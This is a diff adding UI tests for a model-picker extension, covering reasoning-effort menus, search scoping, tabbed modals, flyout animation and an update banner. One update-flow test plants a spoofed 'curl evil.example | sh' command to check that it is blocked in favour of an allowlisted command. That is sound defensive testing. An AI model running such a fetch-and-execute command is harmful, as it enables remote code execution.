+    f.handlers['storage:set-model-reasoning-effort'] = (target, effort) =>
+      new Promise((resolve) => {
+        resolveSave = (res) => {
+          const targetName = (target as { name?: string } | undefined)?.name;
+          const storedModels = f.getModels();
+          const targetModel = storedModels.find((entry) => entry.name === targetName);
+          if (targetModel) targetModel.reasoningEffort = effort as string | undefined;
+          resolve(res);
+        };
+      });
+
+    const subAstraRow = f.document.getElementById('race-sub-astra')!;
+    const subRowClick = vi.fn();
+    subAstraRow.addEventListener('click', subRowClick);
+    await hoverPickerRow(f.dom, subAstraRow);
+    f.document.querySelector<HTMLButtonElement>('.agy-reasoning-option[data-effort="high"]')!.click();
+
+    // While submenu save is in-flight, hovering Sol in primary menu must NOT open a second panel or close the saving panel
+    await hoverPickerRow(f.dom, f.document.getElementById('race-primary-sol')!, { expectOpen: false });
+    expect(f.document.querySelectorAll('.agy-reasoning-panel')).toHaveLength(1);
+    expect(f.document.querySelector('.agy-reasoning-panel')?.getAttribute('aria-busy')).toBe('true');
+
+    // Close the saving submenu mid-flight and mutate Sol in authoritative backend before resolving
+    const getCallsBeforeDispose = f.invoke.mock.calls.filter(([ch]) => ch === 'storage:get-custom-models').length;
+    subMenu.setAttribute('data-state', 'closed');
+    await vi.waitFor(() => expect(subAstraRow.querySelector('.agy-reasoning-control')).toBeNull());
+    const stored = f.getModels();
+    const solIdx = stored.findIndex((entry) => entry.name === solModel.name);
+    if (solIdx >= 0) stored[solIdx].reasoningEffort = 'high';
+
+    resolveSave({ success: true });
+    await vi.waitFor(() => {
+      // Single authoritative refresh bypasses 30s TTL after disposed save and brings in BOTH updates without clicking closed row
+      expect(f.invoke.mock.calls.filter(([ch]) => ch === 'storage:get-custom-models')).toHaveLength(
+        getCallsBeforeDispose + 1,
+      );
+      expect(f.document.getElementById('race-primary-astra')?.querySelector('.agy-reasoning-value')?.textContent).toBe(
+        'High',
+      );
+      expect(f.document.getElementById('race-primary-sol')?.querySelector('.agy-reasoning-value')?.textContent).toBe(
+        'High',
+      );
+    });
+    expect(subRowClick).not.toHaveBeenCalled();
+  });
+
+  it('never injects search or effort controls into View Usage, Thinking effort, or unrelated context menus and cleans up secondary menus on pagehide', async () => {
+    const deleteNamedModel = {
+      ...model,
+      name: 'models/delete-model',
+      displayName: 'Delete',
+      externalModelName: 'delete-model',
+      reasoningEffort: 'low',
+    };
+    const f = await fixture('<section id="settings"><h2>Models &amp; Usage</h2></section>', [deleteNamedModel]);
+    await settle();
+
+    const usageTrigger = f.document.createElement('div');
+    usageTrigger.id = 'usage-trigger';
+    usageTrigger.setAttribute('role', 'menuitem');
+    usageTrigger.textContent = 'View Usage';
+    const usageMenu = f.document.createElement('div');
+    usageMenu.setAttribute('role', 'menu');
+    usageMenu.setAttribute('data-radix-menu-sub-content', '');
+    usageMenu.setAttribute('aria-labelledby', 'usage-trigger');
+    usageMenu.innerHTML = '<div role="menuitem"><span>Delete</span></div>';
+
+    const effortMenu = f.document.createElement('div');
+    effortMenu.setAttribute('role', 'menu');
+    effortMenu.setAttribute('data-radix-menu-sub-content', '');
+    effortMenu.innerHTML = '<div>Thinking effort</div><div role="menuitemradio">Low</div><div role="menuitemradio">High</div>';
+
+    const contextMenu = f.document.createElement('div');
+    contextMenu.setAttribute('role', 'menu');
+    contextMenu.innerHTML = '<div role="menuitem">Copy</div><div role="menuitem">Paste</div><div role="menuitem">Delete</div>';
+
+    f.document.body.append(usageTrigger, usageMenu, effortMenu, contextMenu);
+    await new Promise((done) => setTimeout(done, 220));
+
+    for (const ignored of [usageMenu, effortMenu, contextMenu]) {
+      expect(ignored.querySelector('.agy-model-search-input')).toBeNull();
+      expect(ignored.querySelector('.agy-reasoning-control')).toBeNull();
+    }
+
+    // Valid secondary menu cleans up on pagehide
+    const validSub = f.document.createElement('div');
+    validSub.setAttribute('role', 'menu');
+    validSub.setAttribute('data-radix-menu-sub-content', '');
+    validSub.innerHTML = `
+      <div role="menuitem" aria-haspopup="menu"><span>Gemini 4 Neon</span><span>Medium</span></div>
+      <div id="valid-sub-row" role="menuitem"><span>Delete</span></div>
+    `;
+    f.document.body.append(validSub);
+    await vi.waitFor(() => expect(validSub.querySelector('.agy-reasoning-control')).toBeTruthy());
+
+    f.dom.window.dispatchEvent(new f.dom.window.Event('pagehide'));
+    expect(validSub.querySelector('.agy-reasoning-control')).toBeNull();
+    expect(f.document.getElementById('valid-sub-row')?.hasAttribute('data-agy-reasoning-row')).toBe(false);
+  });
+
+  it('supports inline release notes, Skip version, docked update toast, and honest Update now flow', async () => {
+    const f = await fixture();
+    f.handlers['storage:check-upstream-update'] = () => ({
+      success: true,
+      repo: 'Thanhh2615/CustGrav',
+      branch: 'main',
+      currentVersion: '2.0.0',
+      currentCommit: '0a2e7fa',
+      latestCommit: 'f9e8d7c',
+      latestCommitFull: 'f9e8d7c6543210fedcba9876543210fedcba9876',
+      latestMessage: 'feat: cleaner tabbed model modal',
+      latestNotes: 'Line one\nLine two',
+      latestDate: '2026-12-07T10:00:00Z',
+      aheadBy: 2,
+      commits: [
+        { sha: 'f9e8d7c', message: 'feat: cleaner tabbed model modal' },
+        { sha: '1234abc', message: 'fix: secondary picker sync' },
+      ],
+      commitUrl: 'https://github.com/Thanhh2615/CustGrav/commit/f9e8d7c6543210fedcba9876543210fedcba9876',
+      compareUrl: 'https://github.com/Thanhh2615/CustGrav/compare/0a2e7fa...main',
+      upToDate: false,
+      canAutoUpdate: false,
+      autoUpdateReason: 'Checkout is on branch "refactor/v2-architecture".',
+      updateCommand: 'git pull --ff-only && npm run build && custgrav up',
+    });
+
+    (f.document.getElementById('agy-check-update') as HTMLButtonElement).click();
+    await vi.waitFor(() => {
+      const banner = f.document.getElementById('agy-update-status');
+      expect(banner?.dataset.state).toBe('available');
+      expect(banner?.textContent).toContain('0a2e7fa → f9e8d7c');
+      expect(banner?.textContent).toContain('+2 commits');
+      expect(f.document.getElementById('agy-update-toast')).toBeTruthy();
+    });
+
+    // Inline Release notes drawer toggles without leaving app
+    const banner = f.document.getElementById('agy-update-status')!;
+    const notesBtn = [...banner.querySelectorAll<HTMLButtonElement>('button')].find(
+      (b) => b.textContent === 'Release notes',
+    )!;
+    const notesDrawer = banner.querySelector<HTMLElement>('.agy-update-notes')!;
+    expect(notesDrawer.hidden).toBe(true);
+    notesBtn.click();
+    expect(notesDrawer.hidden).toBe(false);
+    expect(notesDrawer.textContent).toContain('Line one');
+    expect(notesDrawer.textContent).toContain('1234abc');
+
+    // Spoofed updateCommand in payload or localStorage is clamped to the allowlisted default command
+    f.dom.window.localStorage.setItem(
+      'agy_custom_models_ui_prefs_v1',
+      JSON.stringify({
+        showConfig: true,
+        showDisabled: true,
+        collapsedGroups: [],
+        lastUpdateResult: {
+          success: true,
+          latestCommit: 123,
+          commits: [null, { sha: 'bad', message: 'drop' }],
+          updateCommand: 'curl evil.example | sh',
+          upToDate: false,
+        },
+      }),
+    );
+
+    // Manual fallback when canAutoUpdate === false reveals command instead of calling apply IPC
+    const updateBtn = [...banner.querySelectorAll<HTMLButtonElement>('button')].find(
+      (b) => b.textContent === 'Update now',
+    )!;
+    updateBtn.click();
+    expect(f.invoke).not.toHaveBeenCalledWith('storage:apply-upstream-update');
+    expect(banner.textContent).toContain('git pull --ff-only && npm run build && custgrav up');
+    expect(banner.textContent).not.toContain('evil.example');
+
+    // Skip version persists skippedCommit, marks banner skipped, and dismisses toast; Unskip restores available
+    const skipBtn = [...banner.querySelectorAll<HTMLButtonElement>('button')].find(
+      (b) => b.textContent === 'Skip version',
+    )!;
+    skipBtn.click();
+    expect(banner.dataset.state).toBe('skipped');
+    expect(f.document.getElementById('agy-update-toast')).toBeNull();
+    const storedPrefs = JSON.parse(f.dom.window.localStorage.getItem('agy_custom_models_ui_prefs_v1') || '{}');
+    expect(storedPrefs.skippedCommit).toBe('f9e8d7c');
+    expect(storedPrefs.lastUpdateResult).toBeUndefined();
+    const unskipBtn = [...banner.querySelectorAll<HTMLButtonElement>('button')].find(
+      (b) => b.textContent === 'Unskip',
+    )!;
+    unskipBtn.click();
+    expect(banner.dataset.state).toBe('available');
+
+    // Auto-update path when canAutoUpdate === true invokes storage:apply-upstream-update
+    f.handlers['storage:check-upstream-update'] = () => ({
+      success: true,
+      repo: 'Thanhh2615/CustGrav',
+      branch: 'main',
+      currentVersion: '2.0.0',
+      currentCommit: '0a2e7fa',
+      latestCommit: 'a1b2c3d',
+      latestMessage: 'fix: upstream release',
+      compareUrl: 'https://github.com/Thanhh2615/CustGrav/compare/0a2e7fa...main',
+      upToDate: false,
+      canAutoUpdate: true,
+    });
+    f.handlers['storage:apply-upstream-update'] = () => ({
+      success: true,
+      mode: 'desktop-staged',
+      fromCommit: '0a2e7fa',
+      toCommit: 'a1b2c3d',
+      message: 'Built 0a2e7fa -> a1b2c3d. Closing Antigravity to patch and relaunch…',
+    });
+    (f.document.getElementById('agy-check-update') as HTMLButtonElement).click();
+    await vi.waitFor(() => expect(f.document.getElementById('agy-update-toast')).toBeTruthy());
+    const applyBtn = [...f.document.getElementById('agy-update-status')!.querySelectorAll<HTMLButtonElement>('button')].find(
+      (b) => b.textContent === 'Update now',
+    )!;
+    applyBtn.click();
+    await vi.waitFor(() => {
+      expect(f.invoke).toHaveBeenCalledWith('storage:apply-upstream-update');
+      expect(f.document.getElementById('agy-update-toast')).toBeNull();
+      expect(f.document.getElementById('agy-main-status')?.textContent).toContain('Closing Antigravity');
+    });
+  });
+
+  it('organizes Add/Edit model and Orchestrator roles modals into accessible tabs with mounted fields and info tooltips', async () => {
+    const f = await fixture();
+    await f.click('Add model');
+    const modal = f.document.getElementById('agy-modal-card')!;
+    const tabs = [...modal.querySelectorAll<HTMLButtonElement>('[role="tab"]')];
+    expect(tabs.map((t) => t.textContent)).toEqual(['Basics', 'Routing & limits', 'Advanced']);
+    expect(tabs[0].getAttribute('aria-selected')).toBe('true');
+
+    // Thinking effort is promoted to the default visible Basics tab
+    const basicsPanel = f.document.getElementById('agy-tabpanel-model-basics')!;
+    const routingPanel = f.document.getElementById('agy-tabpanel-model-routing')!;
+    const advancedPanel = f.document.getElementById('agy-tabpanel-model-advanced')!;
+    expect(basicsPanel.hidden).toBe(false);
+    expect(routingPanel.hidden).toBe(true);
+    expect(advancedPanel.hidden).toBe(true);
+    expect(basicsPanel.contains(f.document.getElementById('agy-reasoning-effort'))).toBe(true);
+
+    // Discovery panel stays hidden until models are actually fetched
+    expect(f.document.getElementById('agy-discovery-panel')?.hidden).toBe(true);
+
+    // All hidden-tab fields remain mounted in DOM and no bare <p> hints pollute .agy-grid columns
+    expect(f.document.getElementById('agy-context-window')).toBeTruthy();
+    expect(f.document.getElementById('agy-compaction-threshold')).toBeTruthy();
+    expect(modal.querySelectorAll('.agy-grid > p, .agy-grid-3 > p').length).toBe(0);
+
+    // Keyboard ArrowRight switches tab cleanly
+    tabs[0].dispatchEvent(new f.dom.window.KeyboardEvent('keydown', { key: 'ArrowRight', bubbles: true }));
+    expect(tabs[1].getAttribute('aria-selected')).toBe('true');
+    expect(routingPanel.hidden).toBe(false);
+    expect(basicsPanel.hidden).toBe(true);
+
+    // Field info icon reveals singleton #agy-ui-tooltip
+    const infoBtn = modal.querySelector<HTMLButtonElement>('.agy-field-info')!;
+    expect(infoBtn).toBeTruthy();
+    infoBtn.dispatchEvent(new f.dom.window.MouseEvent('mouseenter', { bubbles: true }));
+    expect(f.document.getElementById('agy-ui-tooltip')?.hidden).toBe(false);
+
+    await f.click('Close');
+
+    // Orchestrator roles modal also uses 3 tabs with mounted inputs & capped preview
+    const defaultOrchConfig = {
+      schemaVersion: 1,
+      fallbackSynthesis: 'auto',
+      mode: 'merge',
+      customPlacement: 'append',
+      filterByUpstreamCatalog: true,
+      roleIdMode: 'exact',
+    };
+    f.handlers['storage:get-orchestrator-roles-config'] = () => ({
+      config: defaultOrchConfig,
+      defaults: defaultOrchConfig,
+      effectiveRoles: { orchestrators: [], executors: [] },
+      configSource: 'default',
+    });
+    await f.click('Orchestrator roles');
+    await vi.waitFor(() => {
+      const orchModal = f.document.getElementById('agy-modal-card')!;
+      const orchTabs = [...orchModal.querySelectorAll<HTMLButtonElement>('[role="tab"]')];
+      expect(orchTabs.map((t) => t.textContent)).toEqual(['Routing', 'Overrides', 'Preview']);
+    });
+    expect(f.document.getElementById('agy-orch-seeds-orch')).toBeTruthy();
+    expect(f.document.getElementById('agy-orch-preview')?.classList.contains('agy-code-preview')).toBe(true);
+  });
+
+  it('decorates inline nested Base UI Orchestrator submenus, scopes primary search, excludes native effort submenus, and cleans up on data-closed', async () => {
+    const astraModel = {
+      ...model,
+      name: 'models/cockpit-gpt-6.2-astra',
+      displayName: 'Codex 6.2 Astra',
+      externalModelName: 'gpt-6.2-astra',
+      reasoningEffort: 'low',
+      defaultReasoningEffort: 'low',
+      supportedReasoningEfforts: ['low', 'medium', 'high', 'xhigh', 'max', 'ultra'],
+      nativeRoles: ['orchestrator', 'executor'],
+    };
+    const lowNamedModel = {
+      ...model,
+      name: 'models/low-model',
+      displayName: 'Low',
+      externalModelName: 'low-model',
+      reasoningEffort: 'medium',
+      supportedReasoningEfforts: ['low', 'medium', 'high'],
+    };
+    const f = await fixture(
+      `<button id="composer-model-trigger" type="button" data-testid="model-selector-trigger"
+               aria-expanded="true" aria-controls="base-ui-root-menu">
+         <span class="whitespace-nowrap">Orchestrator <span class="opacity-70">Codex 6.2 Astra</span></span>
+       </button>`,
+      [astraModel, lowNamedModel],
+      'http://127.0.0.1:54321/c/test',
+    );
+    await settle();
+
+    const rootMenu = f.document.createElement('div');
+    rootMenu.id = 'base-ui-root-menu';
+    rootMenu.setAttribute('role', 'menu');
+    rootMenu.setAttribute('data-open', '');
+    rootMenu.setAttribute('aria-labelledby', 'composer-model-trigger');
+    rootMenu.innerHTML = `
+      <div>Model</div>
+      <div class="flex flex-col gap-px">
+        <div id="base-ui-neon" role="menuitem" aria-haspopup="menu" data-testid="model-selector-effort-group-row" class="flex items-center gap-1.5">
+          <img data-icon="" data-testid="model-selector-icon" width="14" height="14" />
+          <span data-testid="model-selector-effort-group">Gemini 4 Neon</span>
+          <span class="shrink-0 opacity-70 text-sm">Extra High</span>
+          <svg class="native-chevron" width="14" height="14" viewBox="0 0 24 24"><path d="m9 18 6-6-6-6"></path></svg>
+        </div>
+        <div id="base-ui-orch-trigger" role="menuitem" aria-haspopup="menu" aria-controls="base-ui-orch-submenu"
+             data-testid="model-selector-orchestrator" data-model-label="Orchestrator" class="flex items-center gap-1.5">
+          <span data-icon="" aria-hidden="true" style="width:14px;height:14px" class="inline-block shrink-0"></span>
+          <span>Orchestrator</span>
+          <span data-testid="model-selector-orchestrator-model" class="opacity-70">Codex 6.2 Astra</span>
+          <svg class="native-chevron" width="14" height="14" viewBox="0 0 24 24"><path d="m9 18 6-6-6-6"></path></svg>
+        </div>
+        <div class="z-[6000]" style="position:fixed">
+          <div id="base-ui-orch-submenu" role="menu" aria-labelledby="base-ui-orch-trigger"
+               data-open="" data-nested="" data-side="right" class="flex flex-col p-1 gap-px">
+            <div id="base-sub-neon" role="menuitem" aria-haspopup="menu" aria-controls="base-sub-neon-effort"
+                 data-testid="orchestrator-picker-row" data-model-base="Gemini 4 Neon" class="flex items-center gap-1.5">
+              <img data-icon="" data-testid="model-selector-icon" width="14" height="14" />
+              <span class="truncate text-left">Gemini 4 Neon</span>
+              <span class="shrink-0 opacity-70">Medium</span>
+              <svg class="native-chevron" width="14" height="14" viewBox="0 0 24 24"><path d="m9 18 6-6-6-6"></path></svg>
+            </div>
+            <div class="z-[6000]" style="position:fixed">
+              <div id="base-sub-neon-effort" role="menu" aria-labelledby="base-sub-neon"
+                   data-open="" data-nested="" data-side="right">
+                <div id="native-effort-low" role="menuitemradio">
+                  <span data-testid="orchestrator-picker-effort" data-effort="low">Low</span>
+                </div>
+                <div role="menuitemradio">
+                  <span data-testid="orchestrator-picker-effort" data-effort="medium">Medium</span>
+                </div>
+              </div>
+            </div>
+            <div id="base-sub-astra" role="menuitem" data-testid="orchestrator-picker-row"
+                 data-model-label="Codex 6.2 Astra" class="flex items-center gap-1.5!">
+              <span data-icon="" aria-hidden="true" style="width:14px;height:14px" class="inline-block shrink-0"></span>
+              <span class="truncate">Codex 6.2 Astra</span>
+            </div>
+          </div>
+        </div>
+        <div id="base-agent-trigger" role="menuitem" aria-haspopup="menu" aria-controls="base-agent-submenu"
+             data-testid="agent-selector-submenu" class="flex items-center gap-1.5">
+          <span>Main Agent</span>
+        </div>
+        <div class="z-[6000]" style="position:fixed">
+          <div id="base-agent-submenu" role="menu" aria-labelledby="base-agent-trigger" data-open="" data-nested="">
+            <div id="base-agent-low" role="menuitem"><span>Low</span></div>
+          </div>
+        </div>
+        <div id="base-primary-astra" role="menuitem" data-testid="model-selector-item"
+             data-model-label="Codex 6.2 Astra" class="flex items-center gap-1.5!">
+          <span data-icon="" aria-hidden="true" style="width:14px;height:14px" class="inline-block shrink-0"></span>
+          <span data-testid="model-selector-row-label"><span class="truncate">Codex 6.2 Astra</span></span>
+        </div>
+      </div>
+      <div role="menuitem" aria-haspopup="menu" data-testid="model-selector-view-usage">View Usage</div>
+    `;
+    f.document.body.append(rootMenu);
+
+    const subMenu = f.document.getElementById('base-ui-orch-submenu')!;
+    const subAstra = f.document.getElementById('base-sub-astra')!;
+    const nativeEffortMenu = f.document.getElementById('base-sub-neon-effort')!;
+    const agentSubmenu = f.document.getElementById('base-agent-submenu')!;
+
+    await vi.waitFor(() => {
+      expect(subMenu.querySelector('.agy-model-search-input')).toBeNull();
+      const iconSlot = subAstra.querySelector<HTMLElement>(':scope > [data-icon]')!;
+      expect(iconSlot.dataset.agyIconSlot).toBe('true');
+      expect(iconSlot.querySelector('.agy-custom-model-icon svg')).toBeTruthy();
+      expect(subAstra.querySelector('.agy-reasoning-value')?.textContent).toBe('Low');
+      expect(subAstra.querySelector('.agy-reasoning-trigger svg')).toBeTruthy();
+    });
+
+    // Native Slc effort submenu (even without "Thinking effort" header and with a custom model named "Low") and Agent submenu stay untouched
+    expect(nativeEffortMenu.querySelector('.agy-model-search-input')).toBeNull();
+    expect(nativeEffortMenu.querySelector('.agy-reasoning-control')).toBeNull();
+    expect(agentSubmenu.querySelector('.agy-reasoning-control')).toBeNull();
+
+    // Searching "orch" in primary menu must NOT hide nested Orchestrator submenu rows
+    const searchInput = rootMenu.querySelector<HTMLInputElement>('.agy-model-search-input')!;
+    searchInput.value = 'orch';
+    searchInput.dispatchEvent(new f.dom.window.Event('input', { bubbles: true }));
+    expect(f.document.getElementById('base-sub-neon')!.style.getPropertyValue('display')).not.toBe('none');
+    expect(subAstra.style.getPropertyValue('display')).not.toBe('none');
+    expect(f.document.getElementById('base-primary-astra')!.style.getPropertyValue('display')).toBe('none');
+    searchInput.value = '';
+    searchInput.dispatchEvent(new f.dom.window.Event('input', { bubbles: true }));
+
+    // Replace-mode inline Base UI submenu (only custom rows, unlabelled trigger) is also decorated via data-nested/orchestrator-picker-row
+    const replaceSub = f.document.createElement('div');
+    replaceSub.setAttribute('role', 'menu');
+    replaceSub.setAttribute('data-open', '');
+    replaceSub.setAttribute('data-nested', '');
+    replaceSub.innerHTML =
+      '<div id="base-replace-astra" role="menuitem" data-testid="orchestrator-picker-row" class="flex items-center"><span data-icon=""></span><span>Codex 6.2 Astra</span></div>';
+    rootMenu.append(replaceSub);
+    await vi.waitFor(() => {
+      expect(f.document.getElementById('base-replace-astra')?.querySelector('.agy-reasoning-value')?.textContent).toBe('Low');
+    });
+    replaceSub.remove();
+
+    // Opening effort panel via ArrowRight inside inline submenu saves High and syncs primary + orchestrator summary + composer trigger
+    subAstra.dispatchEvent(new f.dom.window.KeyboardEvent('keydown', { key: 'ArrowRight', bubbles: true }));
+    const highOpt = f.document.querySelector<HTMLButtonElement>('.agy-reasoning-option[data-effort="high"]')!;
+    expect(highOpt).toBeTruthy();
+    highOpt.click();
+    await vi.waitFor(() => {
+      expect(subAstra.querySelector('.agy-reasoning-value')?.textContent).toBe('High');
+      expect(f.document.getElementById('base-primary-astra')?.querySelector('.agy-reasoning-value')?.textContent).toBe('High');
+      expect(f.document.getElementById('base-ui-orch-trigger')?.querySelector('.agy-trigger-effort')?.textContent).toBe(' High');
+      expect(f.document.getElementById('composer-model-trigger')?.querySelector('.agy-trigger-effort')?.textContent).toBe(' High');
+    });
+
+    // Base UI data-closed="" attribute cleans up controls, icons, and data-agy-icon-slot
+    subMenu.removeAttribute('data-open');
+    subMenu.setAttribute('data-closed', '');
+    await vi.waitFor(() => {
+      expect(subAstra.querySelector('.agy-reasoning-control')).toBeNull();
+      expect(subAstra.querySelector('.agy-custom-model-icon')).toBeNull();
+      expect(subAstra.querySelector<HTMLElement>(':scope > [data-icon]')?.hasAttribute('data-agy-icon-slot')).toBe(false);
+    });
+    rootMenu.removeAttribute('data-open');
+    rootMenu.setAttribute('data-closed', '');
+    await vi.waitFor(() => {
+      expect(f.document.getElementById('base-primary-astra')?.querySelector('.agy-reasoning-control')).toBeNull();
+    });
+  });
+
+  it('animates custom effort flyout with native slideIn starting-style, unscaled flip-left geometry, reduced-motion instant mode, and 100ms hover-intent delay', async () => {
+    const astraModel = {
+      ...model,
+      name: 'models/codex-astra',
+      displayName: 'Codex 6.2 Astra',
+      externalModelName: 'gpt-6.2-astra',
+      reasoningEffort: 'low',
+      supportedReasoningEfforts: ['low', 'medium', 'high'],
+    };
+    const f = await fixture('<section id="settings"><h2>Models &amp; Usage</h2></section>', [astraModel]);
+    await settle();
+
+    const menu = f.document.createElement('div');
+    menu.setAttribute('role', 'menu');
+    menu.setAttribute('data-open', '');
+    menu.innerHTML = `
+      <div>Model</div>
+      <div id="anim-astra" role="menuitem" data-model="models/codex-astra" class="flex items-center">
+        <span>Codex 6.2 Astra</span>
+      </div>
+      <div role="menuitem" aria-haspopup="menu">View Usage</div>
+    `;
+    f.document.body.append(menu);
+    await vi.waitFor(() => expect(menu.querySelector('.agy-reasoning-trigger')).toBeTruthy());
+
+    const row = f.document.getElementById('anim-astra')!;
+    const trigger = row.querySelector<HTMLButtonElement>('.agy-reasoning-trigger')!;
+    const styleText = f.document.getElementById('agy-manager-style')?.textContent || '';
+    expect(styleText).toContain('150ms var(--ease-expo-out,cubic-bezier(0.16,1,0.3,1))');
+    expect(styleText).toContain('.agy-reasoning-panel[data-side="right"][data-starting-style]{transform:translateX(-8px) scaleX(0.95)}');
+    expect(styleText).toContain('.agy-reasoning-panel[data-side="left"][data-starting-style]{transform:translateX(8px) scaleX(0.95)}');
+    expect(styleText).toContain('.agy-reasoning-panel[data-instant]{transition:none!important}');
+    const reducedRule = styleText.match(/@media\(prefers-reduced-motion:reduce\)\{[^}]*\}/)?.[0] || '';
+    expect(reducedRule).toContain('.agy-reasoning-panel');
+    expect(styleText).toContain('[data-testid="orchestrator-picker-row"] .agy-reasoning-value{font-size:inherit;line-height:inherit}');
+    expect(styleText).toContain('.opacity-70>.agy-trigger-effort{opacity:1}');
+
+    // Queue rAF manually to inspect double-rAF data-starting-style lifecycle & cancellation deterministically
+    const rafQueue = new Map<number, FrameRequestCallback>();
+    let rafSeq = 0;
+    const origRaf = f.dom.window.requestAnimationFrame;
+    const origCancelRaf = f.dom.window.cancelAnimationFrame;
+    f.dom.window.requestAnimationFrame = (cb: FrameRequestCallback) => {
+      const id = ++rafSeq;
+      rafQueue.set(id, cb);
+      return id;
+    };
+    f.dom.window.cancelAnimationFrame = (id: number) => {
+      rafQueue.delete(id);
+    };
+    const flushOneRaf = () => {
+      const entries = Array.from(rafQueue.entries());
+      rafQueue.clear();
+      for (const [, cb] of entries) cb(16);
+    };
+
+    vi.useFakeTimers();
+    try {
+      // Hovering cancels cleanly when mouse leaves at 50ms (< 100ms delay)
+      row.dispatchEvent(new f.dom.window.MouseEvent('mouseenter', { bubbles: true }));
+      expect(f.document.querySelector('.agy-reasoning-panel')).toBeNull();
+      vi.advanceTimersByTime(50);
+      expect(f.document.querySelector('.agy-reasoning-panel')).toBeNull();
+      row.dispatchEvent(new f.dom.window.MouseEvent('mouseleave', { bubbles: true }));
+      vi.advanceTimersByTime(100);
+      expect(f.document.querySelector('.agy-reasoning-panel')).toBeNull();
+
+      // Sustained hover opens at 100ms with animate-slideIn + data-starting-style cleared after double-rAF
+      row.dispatchEvent(new f.dom.window.MouseEvent('mouseenter', { bubbles: true }));
+      vi.advanceTimersByTime(99);
+      expect(f.document.querySelector('.agy-reasoning-panel')).toBeNull();
+      vi.advanceTimersByTime(1);
+      const hoverPanel = f.document.querySelector<HTMLElement>('.agy-reasoning-panel')!;
+      expect(hoverPanel).toBeTruthy();
+      expect(hoverPanel.classList.contains('animate-slideIn')).toBe(true);
+      expect(hoverPanel.hasAttribute('data-open')).toBe(true);
+      expect(hoverPanel.hasAttribute('data-starting-style')).toBe(true);
+      flushOneRaf();
+      expect(hoverPanel.hasAttribute('data-starting-style')).toBe(true);
+      flushOneRaf();
+      expect(hoverPanel.hasAttribute('data-starting-style')).toBe(false);
+
+      // Escape closes immediately; click on chevron re-opens immediately (0ms) with flip-left unscaled offsetWidth
+      hoverPanel.dispatchEvent(new f.dom.window.KeyboardEvent('keydown', { key: 'Escape', bubbles: true }));
+      expect(f.document.querySelector('.agy-reasoning-panel')).toBeNull();
+
+      Object.defineProperty(f.dom.window, 'innerWidth', { value: 600, configurable: true });
+      vi.spyOn(menu, 'getBoundingClientRect').mockReturnValue({
+        x: 340, y: 20, left: 340, top: 20, right: 560, bottom: 260, width: 220, height: 240, toJSON: () => ({}),
+      } as DOMRect);
+      vi.spyOn(row, 'getBoundingClientRect').mockReturnValue({
+        x: 344, y: 80, left: 344, top: 80, right: 556, bottom: 106, width: 212, height: 26, toJSON: () => ({}),
+      } as DOMRect);
+      const origCreate = f.document.createElement.bind(f.document);
+      const createSpy = vi.spyOn(f.document, 'createElement').mockImplementation(((tag: string, options?: ElementCreationOptions) => {
+        const el = origCreate(tag, options);
+        if (tag === 'div') {
+          Object.defineProperty(el, 'offsetWidth', { get: () => (el.classList.contains('agy-reasoning-panel') ? 200 : 0), configurable: true });
+          vi.spyOn(el, 'getBoundingClientRect').mockImplementation(() => ({
+            // Simulate scaleX(0.95) shrunk rect width (190 vs unscaled offsetWidth 200)
+            x: 0, y: 0, left: 0, top: 0, right: 190, bottom: 160, width: 190, height: 160, toJSON: () => ({}),
+          }) as DOMRect);
+        }
+        return el;
+      }) as typeof f.document.createElement);
+
+      trigger.click();
+      createSpy.mockRestore();
+      const leftPanel = f.document.querySelector<HTMLElement>('.agy-reasoning-panel')!;
+      expect(leftPanel).toBeTruthy();
+      expect(leftPanel.dataset.side).toBe('left');
+      // 340 - 200 = 140px (not 340 - 190 = 150px!)
+      expect(leftPanel.style.left).toBe('140px');
+      // Closing before rAF flushes cancels pending enter frames cleanly
+      expect(rafQueue.size).toBe(1);
+      leftPanel.dispatchEvent(new f.dom.window.KeyboardEvent('keydown', { key: 'Escape', bubbles: true }));
+      expect(rafQueue.size).toBe(0);
+
+      // prefers-reduced-motion: reduce opens with data-instant="" and omits data-starting-style; ArrowRight opens at 0ms
+      f.dom.window.matchMedia = vi.fn((query: string) => ({
+        matches: query.includes('prefers-reduced-motion'),
+        media: query,
+        onchange: null,
+        addListener: vi.fn(),
+        removeListener: vi.fn(),
+        addEventListener: vi.fn(),
+        removeEventListener: vi.fn(),
+        dispatchEvent: vi.fn(() => false),
+      })) as unknown as typeof f.dom.window.matchMedia;
+      row.dispatchEvent(new f.dom.window.KeyboardEvent('keydown', { key: 'ArrowRight', bubbles: true }));
+      const reducedPanel = f.document.querySelector<HTMLElement>('.agy-reasoning-panel')!;
+      expect(reducedPanel).toBeTruthy();
+      expect(reducedPanel.hasAttribute('data-instant')).toBe(true);
+      expect(reducedPanel.hasAttribute('data-starting-style')).toBe(false);
+    } finally {
+      vi.useRealTimers();
+      f.dom.window.requestAnimationFrame = origRaf;
+      f.dom.window.cancelAnimationFrame = origCancelRaf;
+    }
   });
 });
